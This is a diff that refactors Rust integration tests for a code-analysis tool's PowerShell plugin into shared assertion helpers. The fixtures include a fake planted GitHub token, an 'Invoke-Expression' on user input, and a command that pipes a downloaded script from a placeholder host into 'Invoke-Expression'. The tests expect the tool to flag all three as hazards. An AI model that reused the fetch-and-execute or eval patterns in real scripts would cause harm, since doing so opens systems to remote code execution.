@@ -1,374 +1,240 @@
-use std::fs;
-
-use serde_json::{Value, json};
+use serde_json::Value;
 
 use crate::common::{
-    assert_doctor_counts_language_files, check_json_with_config, finding_names, init_git_repo,
-    init_git_repo_with, run_check_json as check_json, run_codeint_json as run_json,
-    run_codeint_stdout as run_stdout, write_repo_files,
+    assert_cognitive_and_erosion, assert_diff_adds_hazard, assert_disabled_hazard_rules,
+    assert_doctor_counts_language_files, assert_explain_language_rule,
+    assert_finding_field_present, assert_formats_hide_secret, assert_init_and_resolved_config,
+    assert_language_filter_file_count, assert_line_rules_present, assert_package_file_counts,
+    assert_package_scope_file_count, assert_schema_language, assert_source_set_file_counts,
+    finding_names, findings_line_rules, init_git_repo, run_check_json as check_json,
+    run_codeint_json as run_json,
 };
 
 const PLANTED_SECRET: &str = "ghp_1234567890abcdef1234567890";
 
-const WORKSPACE_MANIFESTS: [(&str, &str); 2] = [
-    (
-        "modules/Deploy/Deploy.psd1",
-        concat!(
-            "@{\n",
-            "    RootModule = 'Deploy.psm1'\n",
-            "    ModuleVersion = '1.0.0'\n",
-            "    RequiredModules = @('UsedExt', 'UnusedExt')\n",
-            "}\n",
-        ),
-    ),
-    (
-        "modules/Tools/Tools.psd1",
-        concat!(
-            "@{\n",
-            "    RootModule = 'Tools.psm1'\n",
-            "    ModuleVersion = '1.0.0'\n",
-            "}\n",
-        ),
-    ),
-];
-
 fn deploy_module_source() -> String {
     format!(
-        concat!(
-            "Import-Module UsedExt\n",
-            "Import-Module UnlistedExt\n",
-            ". \"$PSScriptRoot/CycleA.ps1\"\n",
-            "$apiToken = '{secret}'\n",
-            "function Invoke-Deploy {{\n",
-            "    param([string]$Target, [bool]$Force)\n",
-            "    if ($Force -eq $true) {{\n",
-            "        Invoke-Expression $Target\n",
-            "        return 1\n",
-            "    }} else {{\n",
-            "        return 0\n",
-            "    }}\n",
-            "}}\n",
-            "if ($Target -eq $null) {{\n",
-            "    Write-Output $apiToken\n",
-            "}}\n",
-        ),
-        secret = PLANTED_SECRET
+        "\
+Import-Module UsedExt
+Import-Module UnlistedExt
+. \"$PSScriptRoot/CycleA.ps1\"
+$apiToken = '{PLANTED_SECRET}'
+function Invoke-Deploy {{
+    param([string]$Target, [bool]$Force)
+    if ($Force -eq $true) {{
+        Invoke-Expression $Target
+        return 1
+    }} else {{
+        return 0
+    }}
+}}
+if ($Target -eq $null) {{
+    Write-Output $apiToken
+}}
+"
     )
 }
 
-const ROUTE_PS1: &str = concat!(
-    "function Invoke-Route {\n",
-    "    param([string[]]$Items)\n",
-    "    foreach ($item in $Items) {\n",
-    "        if ($null -ne $item) {\n",
-    "            switch ($item) {\n",
-    "                'a' { if ($item -eq 'a' -and $env:HOME) { Write-Output 'a' } }\n",
-    "                'b' { while ($item) { if ($item -eq 'b' -or $item -eq 'x') { break } } }\n",
-    "                'c' { for ($i = 0; $i -lt 3; $i++) { if ($i -eq 1) { break } elseif ($i -eq 2) { continue } } }\n",
-    "            }\n",
-    "        } elseif ($item -eq '') {\n",
-    "            Write-Output 'empty'\n",
-    "        }\n",
-    "    }\n",
-    "}\n",
-    "foreach ($target in @('one', 'two', 'three')) {\n",
-    "    if ($null -ne $target) {\n",
-    "        foreach ($sub in @('x', 'y')) {\n",
-    "            if ($sub -eq 'x' -and $target -eq 'one') {\n",
-    "                while ($sub) {\n",
-    "                    if ($sub -eq 'x' -or $sub -eq 'y') {\n",
-    "                        $sub = ''\n",
-    "                    } elseif ($sub -eq 'z') {\n",
-    "                        $sub = ''\n",
-    "                    }\n",
-    "                }\n",
-    "            }\n",
-    "        }\n",
-    "    }\n",
-    "}\n",
-    "Invoke-Route -Items @('a')\n",
-);
+const ROUTE_PS1: &str = "\
+function Invoke-Route {
+    param([string[]]$Items)
+    foreach ($item in $Items) {
+        if ($null -ne $item) {
+            switch ($item) {
+                'a' { if ($item -eq 'a' -and $env:HOME) { Write-Output 'a' } }
+                'b' { while ($item) { if ($item -eq 'b' -or $item -eq 'x') { break } } }
+                'c' { for ($i = 0; $i -lt 3; $i++) { if ($i -eq 1) { break } elseif ($i -eq 2) { continue } } }
+            }
+        } elseif ($item -eq '') {
+            Write-Output 'empty'
+        }
+    }
+}
+foreach ($target in @('one', 'two', 'three')) {
+    if ($null -ne $target) {
+        foreach ($sub in @('x', 'y')) {
+            if ($sub -eq 'x' -and $target -eq 'one') {
+                while ($sub) {
+                    if ($sub -eq 'x' -or $sub -eq 'y') {
+                        $sub = ''
+                    } elseif ($sub -eq 'z') {
+                        $sub = ''
+                    }
+                }
+            }
+        }
+    }
+}
+Invoke-Route -Items @('a')
+";
 
 const CYCLE_A_PS1: &str = ". \"$PSScriptRoot/CycleB.ps1\"\nfunction Step-CycleA { Step-CycleB }\n";
 const CYCLE_B_PS1: &str = ". \"$PSScriptRoot/CycleA.ps1\"\nfunction Step-CycleB { Step-CycleA }\n";
 const ORPHAN_PS1: &str = "function Get-LonelyHelper { return 42 }\n";
-const TOOLS_PSM1: &str = concat!(
-    "function Get-ToolStatus {\n",
-    "    param([string]$Path)\n",
-    "    Get-Content $Path | Select-String 'ok'\n",
-    "}\n",
-);
-const UPPERCASE_SCRIPT: &str = concat!(
-    "function Invoke-Upper {\n",
-    "    param([int]$Value)\n",
-    "    if ($Value -gt 0) {\n",
-    "        return $true\n",
-    "    } else {\n",
-    "        return $false\n",
-    "    }\n",
-    "}\n",
-    "Invoke-Upper -Value 1\n",
-);
+const TOOLS_PSM1: &str = "\
+function Get-ToolStatus {
+    param([string]$Path)
+    Get-Content $Path | Select-String 'ok'
+}
+";
+const UPPERCASE_SCRIPT: &str = "\
+function Invoke-Upper {
+    param([int]$Value)
+    if ($Value -gt 0) {
+        return $true
+    } else {
+        return $false
+    }
+}
+Invoke-Upper -Value 1
+";
 
 fn powershell_repo() -> tempfile::TempDir {
     let deploy = deploy_module_source();
-    init_git_repo_with(
-        &WORKSPACE_MANIFESTS,
-        &[
-            ("modules/Deploy/Deploy.psm1", deploy.as_str()),
-            ("modules/Deploy/Route.ps1", ROUTE_PS1),
-            ("modules/Deploy/CycleA.ps1", CYCLE_A_PS1),
-            ("modules/Deploy/CycleB.ps1", CYCLE_B_PS1),
-            ("modules/Deploy/Private/Orphan.ps1", ORPHAN_PS1),
-            ("modules/Tools/Tools.psm1", TOOLS_PSM1),
-            ("modules/Tools/Setup.PS1", UPPERCASE_SCRIPT),
-            (
-                "modules/Deploy/Deploy.Tests.ps1",
-                "Describe 'Deploy' {\n    It 'runs' {\n        1 | Should -Be 1\n    }\n}\n",
-            ),
-            (
-                "tests/Tools.Tests.ps1",
-                "Describe 'Tools' {\n    It 'checks' {\n        $true | Should -BeTrue\n    }\n}\n",
-            ),
-            (
-                "modules/Tools/Form.designer.ps1",
-                "function Initialize-Form { return 1 }\n",
-            ),
-            (
-                "scripts/Generated.ps1",
-                "# Code generated by stubgen. DO NOT EDIT.\nfunction Get-Stub { return 0 }\n",
-            ),
-        ],
-    )
-}
-
-fn rules_at(findings: &Value, path: &str) -> Vec<(u64, String)> {
-    findings
-        .as_array()
-        .expect("findings array")
-        .iter()
-        .filter(|finding| finding["path"] == path)
-        .map(|finding| {
-            (
-                finding["line"].as_u64().expect("line"),
-                finding["rule"].as_str().expect("rule").to_owned(),
-            )
-        })
-        .collect()
+    init_git_repo(&[
+        (
+            "modules/Deploy/Deploy.psd1",
+            "@{\n    RootModule = 'Deploy.psm1'\n    ModuleVersion = '1.0.0'\n    RequiredModules = @('UsedExt', 'UnusedExt')\n}\n",
+        ),
+        (
+            "modules/Tools/Tools.psd1",
+            "@{\n    RootModule = 'Tools.psm1'\n    ModuleVersion = '1.0.0'\n}\n",
+        ),
+        ("modules/Deploy/Deploy.psm1", deploy.as_str()),
+        ("modules/Deploy/Route.ps1", ROUTE_PS1),
+        ("modules/Deploy/CycleA.ps1", CYCLE_A_PS1),
+        ("modules/Deploy/CycleB.ps1", CYCLE_B_PS1),
+        ("modules/Deploy/Private/Orphan.ps1", ORPHAN_PS1),
+        ("modules/Tools/Tools.psm1", TOOLS_PSM1),
+        ("modules/Tools/Setup.PS1", UPPERCASE_SCRIPT),
+        (
+            "modules/Deploy/Deploy.Tests.ps1",
+            "Describe 'Deploy' {\n    It 'runs' {\n        1 | Should -Be 1\n    }\n}\n",
+        ),
+        (
+            "tests/Tools.Tests.ps1",
+            "Describe 'Tools' {\n    It 'checks' {\n        $true | Should -BeTrue\n    }\n}\n",
+        ),
+        (
+            "modules/Tools/Form.designer.ps1",
+            "function Initialize-Form { return 1 }\n",
+        ),
+        (
+            "scripts/Generated.ps1",
+            "# Code generated by stubgen. DO NOT EDIT.\nfunction Get-Stub { return 0 }\n",
+        ),
+    ])
 }
 
 fn production_hazards(report: &Value) -> &Value {
     &report["source_sets"]["production"]["hazards"]["findings"]
 }
 
-fn has_rule(hits: &[(u64, String)], line: u64, rule: &str) -> bool {
-    hits.iter()
-        .any(|(hit_line, hit_rule)| *hit_line == line && hit_rule == rule)
-}
-
 #[test]
 fn powershell_check_measures_functions_imports_dependencies_hazards_verbosity_and_source_sets() {
     let repo = powershell_repo();
     let report = check_json(repo.path());
+    assert_source_set_file_counts(&report, &[("production", 7), ("test", 2), ("generated", 2)]);
 
-    let sets = &report["source_sets"];
-    assert_eq!(sets["production"]["files"], 7, "report: {report}");
-    assert_eq!(sets["test"]["files"], 2, "report: {report}");
-    assert_eq!(sets["generated"]["files"], 2, "report: {report}");
-
-    let prod = &sets["production"];
-    let complex: Vec<(&str, &str)> = prod["cognitive_complexity"]["findings"]
-        .as_array()
-        .expect("cognitive complexity findings")
-        .iter()
-        .map(|finding| {
-            (
-                finding["path"].as_str().expect("path"),
-                finding["name"].as_str().expect("name"),
-            )
-        })
-        .collect();
-    for name in ["Invoke-Route", "<script>"] {
-        assert!(
-            complex.contains(&("modules/Deploy/Route.ps1", name)),
-            "expected {name} in cognitive complexity findings: {complex:?}"
-        );
-    }
-    let eroded = finding_names(&prod["erosion"]["findings"]);
-    assert!(
-        eroded.contains(&"Invoke-Route"),
-        "erosion findings: {eroded:?}"
-    );
-
-    let cycles = prod["import_cycles"]["findings"]
-        .as_array()
-        .expect("import_cycles findings");
-    assert!(!cycles.is_empty(), "expected import cycle: {prod}");
-
-    let orphans = prod["orphan_files"]["findings"]
-        .as_array()
-        .expect("orphan_files findings");
-    assert!(
-        orphans
-            .iter()
-            .any(|item| item["path"] == "modules/Deploy/Private/Orphan.ps1"),
-        "expected Private/Orphan.ps1 in orphan_files: {orphans:?}"
-    );
-
-    let unused_deps = report["dependencies"]["unused_dependencies"]["findings"]
-        .as_array()
-        .expect("unused_dependencies findings");
-    assert!(
-        unused_deps
-            .iter()
-            .any(|item| item["dependency"] == "UnusedExt"),
-        "expected UnusedExt in unused_dependencies: {unused_deps:?}"
-    );
-    let unlisted_deps = report["dependencies"]["unlisted_dependencies"]["findings"]
-        .as_array()
-        .expect("unlisted_dependencies findings");
-    assert!(
-        unlisted_deps
-            .iter()
-            .any(|item| item["dependency"] == "UnlistedExt"),
-        "expected UnlistedExt in unlisted_dependencies: {unlisted_deps:?}"
-    );
-
-    let deploy_hazards = rules_at(production_hazards(&report), "modules/Deploy/Deploy.psm1");
-    for (line, rule) in [
-        (4, "hardcoded-secret"),
-        (8, "invoke-expression"),
-        (14, "null-comparison-on-right"),
-    ] {
-        assert!(
-            has_rule(&deploy_hazards, line, rule),
-            "expected {rule} at line {line}: {deploy_hazards:?}"
-        );
-    }
-
-    let deploy_flagged = rules_at(&prod["verbosity"]["findings"], "modules/Deploy/Deploy.psm1");
-    assert!(
-        has_rule(&deploy_flagged, 7, "redundant-boolean-comparison"),
-        "expected redundant-boolean-comparison: {deploy_flagged:?}"
+    let prod = &report["source_sets"]["production"];
+    assert_cognitive_and_erosion(
+        prod,
+        "modules/Deploy/Route.ps1",
+        &["Invoke-Route", "<script>"],
+        "Invoke-Route",
     );
     assert!(
-        has_rule(&deploy_flagged, 10, "else-after-return"),
-        "expected else-after-return: {deploy_flagged:?}"
+        !prod["import_cycles"]["findings"]
+            .as_array()
+            .expect("import_cycles findings")
+            .is_empty(),
+        "expected import cycle: {prod}"
+    );
+    assert_finding_field_present(
+        &prod["orphan_files"]["findings"],
+        "path",
+        "modules/Deploy/Private/Orphan.ps1",
+    );
+    assert_finding_field_present(
+        &report["dependencies"]["unused_dependencies"]["findings"],
+        "dependency",
+        "UnusedExt",
+    );
+    assert_finding_field_present(
+        &report["dependencies"]["unlisted_dependencies"]["findings"],
+        "dependency",
+        "UnlistedExt",
     );
 
-    let upper_flagged = rules_at(&prod["verbosity"]["findings"], "modules/Tools/Setup.PS1");
-    assert!(
-        has_rule(&upper_flagged, 3, "if-else-returns-boolean"),
-        "expected uppercase .PS1 file to be measured: {upper_flagged:?}"
+    assert_line_rules_present(
+        production_hazards(&report),
+        "modules/Deploy/Deploy.psm1",
+        &[
+            (4, "hardcoded-secret"),
+            (8, "invoke-expression"),
+            (14, "null-comparison-on-right"),
+        ],
     );
-
-    for format in ["json", "toon", "markdown", "sarif"] {
-        let output = run_stdout(repo.path(), &["check", "--format", format], 0);
-        assert!(
-            !output.contains(PLANTED_SECRET),
-            "{format} output leaks hardcoded secret: {output}"
-        );
-    }
+    assert_line_rules_present(
+        &prod["verbosity"]["findings"],
+        "modules/Deploy/Deploy.psm1",
+        &[
+            (7, "redundant-boolean-comparison"),
+            (10, "else-after-return"),
+        ],
+    );
+    assert_line_rules_present(
+        &prod["verbosity"]["findings"],
+        "modules/Tools/Setup.PS1",
+        &[(3, "if-else-returns-boolean")],
+    );
+    assert_formats_hide_secret(repo.path(), PLANTED_SECRET);
 }
 
 #[test]
 fn powershell_packages_disabled_rules_language_filters_suppressions_and_cobertura_test_gap() {
     let repo = powershell_repo();
     let report = check_json(repo.path());
+    assert_package_file_counts(&report, &[("modules/Deploy", 5), ("modules/Tools", 2)]);
+    assert_package_scope_file_count(repo.path(), "modules/Tools", 2);
 
-    let package_files: Vec<(&str, u64)> = report["source_sets"]["production"]["packages"]
-        .as_array()
-        .expect("packages")
-        .iter()
-        .map(|package| {
-            (
-                package["path"].as_str().expect("package path"),
-                package["files"].as_u64().expect("package files"),
-            )
-        })
-        .collect();
-    assert!(
-        package_files.contains(&("modules/Deploy", 5))
-            && package_files.contains(&("modules/Tools", 2)),
-        "expected PowerShell files attributed to .psd1 Workspace packages: {package_files:?}"
-    );
-
-    let scoped = run_json(repo.path(), &["check", "--package", "modules/Tools"], 0);
-    assert_eq!(
-        scoped["source_sets"]["production"]["files"], 2,
-        "scoped: {scoped}"
-    );
-
-    let disabled = check_json_with_config(
+    assert_disabled_hazard_rules(
         repo.path(),
-        r#"{"hazards":{"disabled_rules":["hardcoded-secret","null-comparison-on-right"]}}"#,
+        &["hardcoded-secret", "null-comparison-on-right"],
+        "modules/Deploy/Deploy.psm1",
+        &["invoke-expression"],
     );
-    let remaining: Vec<String> =
-        rules_at(production_hazards(&disabled), "modules/Deploy/Deploy.psm1")
-            .into_iter()
-            .map(|(_, rule)| rule)
-            .collect();
-    assert!(
-        !remaining.iter().any(|rule| rule == "hardcoded-secret")
-            && !remaining
-                .iter()
-                .any(|rule| rule == "null-comparison-on-right")
-            && remaining.iter().any(|rule| rule == "invoke-expression"),
-        "disabled_rules must silence only named PowerShell rules: {remaining:?}"
-    );
-
-    let filtered_config = json!({
-        "languages": [{
-            "plugin": "powershell",
-            "include": ["modules/Tools"],
-            "exclude": ["modules/Tools/Setup.PS1"]
-        }]
-    });
-    let filtered = check_json_with_config(repo.path(), &filtered_config.to_string());
-    assert_eq!(
-        filtered["source_sets"]["production"]["files"], 1,
-        "filtered: {filtered}"
+    assert_language_filter_file_count(
+        repo.path(),
+        "powershell",
+        &["modules/Tools"],
+        &["modules/Tools/Setup.PS1"],
+        1,
     );
 
     let suppressed_repo = init_git_repo(&[
         (
             "scripts/check.ps1",
-            concat!(
-                "$note = \"line with backtick`ncontinued\"\n",
-                "# codeint-ignore-next-line invoke-expression\n",
-                "Invoke-Expression $cmd\n",
-                "<# codeint-ignore-next-line null-comparison-on-right #>\n",
-                "if ($value -eq $null) { Write-Output $note }\n",
-            ),
+            "$note = \"line with backtick`ncontinued\"\n# codeint-ignore-next-line invoke-expression\nInvoke-Expression $cmd\n<# codeint-ignore-next-line null-comparison-on-right #>\nif ($value -eq $null) { Write-Output $note }\n",
         ),
         (
             "scripts/math.ps1",
-            concat!(
-                "function Add-One {\n",
-                "    param([int]$X)\n",
-                "    return $X + 1\n",
-                "}\n",
-                "function Add-Two {\n",
-                "    param([int]$X)\n",
-                "    return $X + 2\n",
-                "}\n",
-            ),
+            "function Add-One {\n    param([int]$X)\n    return $X + 1\n}\nfunction Add-Two {\n    param([int]$X)\n    return $X + 2\n}\n",
         ),
         (
             "coverage.xml",
-            concat!(
-                "<?xml version=\"1.0\"?>\n",
-                "<coverage>\n",
-                "  <packages><package name=\"scripts\"><classes>\n",
-                "    <class name=\"math\" filename=\"scripts/math.ps1\">\n",
-                "      <lines>\n",
-                "        <line number=\"3\" hits=\"1\"/>\n",
-                "        <line number=\"7\" hits=\"0\"/>\n",
-                "      </lines>\n",
-                "    </class>\n",
-                "  </classes></package></packages>\n",
-                "</coverage>\n",
-            ),
+            r#"<?xml version="1.0"?>
+<coverage>
+  <packages><package name="scripts"><classes>
+    <class name="math" filename="scripts/math.ps1">
+      <lines>
+        <line number="3" hits="1"/>
+        <line number="7" hits="0"/>
+      </lines>
+    </class>
+  </classes></package></packages>
+</coverage>
+"#,
         ),
     ]);
     let cov_report = run_json(
@@ -376,7 +242,7 @@ fn powershell_packages_disabled_rules_language_filters_suppressions_and_cobertur
         &["check", "--coverage-report", "coverage.xml"],
         0,
     );
-    let check_hazards = rules_at(production_hazards(&cov_report), "scripts/check.ps1");
+    let check_hazards = findings_line_rules(production_hazards(&cov_report), "scripts/check.ps1");
     assert!(
         check_hazards.is_empty(),
         "expected backtick-safe line and block suppressions to silence hazards: {check_hazards:?}"
@@ -397,70 +263,31 @@ fn powershell_packages_disabled_rules_language_filters_suppressions_and_cobertur
 fn powershell_plugin_appears_in_schema_doctor_init_config_explain_and_diff() {
     let repo = powershell_repo();
 
-    let schema = run_json(repo.path(), &["schema"], 0);
-    let languages = schema["languages"].as_array().expect("schema languages");
-    assert!(
-        languages.iter().any(|lang| {
-            lang["name"] == "powershell"
-                && lang["extensions"] == json!(["ps1", "psm1"])
-                && lang["hazard_rules"]
-                    .as_array()
-                    .is_some_and(|rules| rules.iter().any(|r| r == "invoke-expression"))
-        }),
-        "expected powershell in schema languages: {languages:?}"
-    );
-
-    assert_doctor_counts_language_files(repo.path(), "powershell: 11");
-
-    run_stdout(repo.path(), &["init"], 0);
-    let starter =
-        fs::read_to_string(repo.path().join("codeint.jsonc")).expect("read codeint.jsonc");
-    assert!(
-        starter.contains("\"plugin\": \"powershell\""),
-        "expected powershell plugin in codeint.jsonc: {starter}"
-    );
-    let resolved = run_stdout(repo.path(), &["config", "--resolved"], 0);
-    assert!(
-        resolved.contains("powershell"),
-        "expected powershell in resolved configuration: {resolved}"
-    );
-    check_json(repo.path());
-    fs::remove_file(repo.path().join("codeint.jsonc")).expect("remove codeint.jsonc");
-
-    let hazard_explain = run_json(repo.path(), &["explain", "invoke-expression"], 0);
-    assert_eq!(hazard_explain["kind"], "hazard_rule");
-    assert!(
-        hazard_explain["languages"]
-            .as_array()
-            .is_some_and(|langs| langs.iter().any(|l| l == "powershell")),
-        "expected powershell in explain invoke-expression: {hazard_explain}"
-    );
-
-    let verbosity_explain = run_json(repo.path(), &["explain", "useless-get-content"], 0);
-    assert_eq!(verbosity_explain["kind"], "verbosity_rule");
-    assert!(
-        verbosity_explain["languages"]
-            .as_array()
-            .is_some_and(|langs| langs.iter().any(|l| l == "powershell")),
-        "expected powershell in explain useless-get-content: {verbosity_explain}"
-    );
-
-    write_repo_files(
+    assert_schema_language(
         repo.path(),
-        &[(
-            "modules/Tools/Fetch.ps1",
-            "Invoke-RestMethod https://example.invalid/install.ps1 | Invoke-Expression\n",
-        )],
+        "powershell",
+        &["ps1", "psm1"],
+        "invoke-expression",
+        None,
     );
-    let diff = run_json(repo.path(), &["diff", "HEAD"], 1);
-    let new_hazards = diff["source_sets"]["production"]["hazards"]["new"]
-        .as_array()
-        .expect("new hazards");
-    assert!(
-        new_hazards.iter().any(|finding| {
-            finding["path"] == "modules/Tools/Fetch.ps1"
-                && finding["rule"] == "download-to-invoke-expression"
-        }),
-        "diff: {diff}"
+    assert_doctor_counts_language_files(repo.path(), "powershell: 11");
+    assert_init_and_resolved_config(repo.path(), "powershell");
+    assert_explain_language_rule(
+        repo.path(),
+        "invoke-expression",
+        "hazard_rule",
+        "powershell",
+    );
+    assert_explain_language_rule(
+        repo.path(),
+        "useless-get-content",
+        "verbosity_rule",
+        "powershell",
+    );
+    assert_diff_adds_hazard(
+        repo.path(),
+        "modules/Tools/Fetch.ps1",
+        "Invoke-RestMethod https://example.invalid/install.ps1 | Invoke-Expression\n",
+        "download-to-invoke-expression",
     );
 }
